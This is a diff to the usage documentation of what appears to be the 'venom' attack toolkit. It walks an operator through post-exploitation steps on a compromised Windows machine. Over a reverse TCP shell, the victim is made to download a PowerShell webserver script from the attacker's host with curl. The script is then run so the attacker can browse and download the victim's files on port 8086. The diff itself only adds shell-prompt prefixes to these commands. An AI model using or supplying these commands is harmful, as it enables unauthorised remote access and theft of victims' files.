@@ -33,16 +33,16 @@
 
    1º - Place this cmdlet in attacker machine apache2 webroot<br />
 
-        cp venom/aux/webserver.ps1 /var/www/html/webserver.ps1
-        service apache2 start  <= 'Skip this step if venom its up and running' ;)
+        root@armagedon:$ cp venom/aux/webserver.ps1 /var/www/html/webserver.ps1
+        root@armagedon:$ service apache2 start  <= 'Skip this step if venom its up and running' ;)
 
    2º - Then upload the webserver using the reverse tcp shell prompt (handler)<br />
 
-        cmd /c curl http://LHOST/webserver.ps1 -o %tmp%\webserver.ps1
+        [SKYNET] C:\Users\pedro\Desktop>  cmd /c curl http://LHOST/webserver.ps1 -o %tmp%\webserver.ps1
 
    3º - Now remote execute webserver using the reverse tcp shell prompt (handler)<br />
 
-        powershell -W 1 -File "$Env:TMP\webserver.ps1" -SForce 3 -STime 16
+        [SKYNET] C:\Users\pedro\Desktop> powershell -W 1 -File "$Env:TMP\webserver.ps1" -SForce 3 -STime 16
 
    4º - In attacker PC access **`'http://RHOST:8086/'`** (web browser) to read/browse/download files.<br />
 ![ijk](https://user-images.githubusercontent.com/23490060/98397228-ef5c1e00-2056-11eb-80b8-440fea0f8660.png)
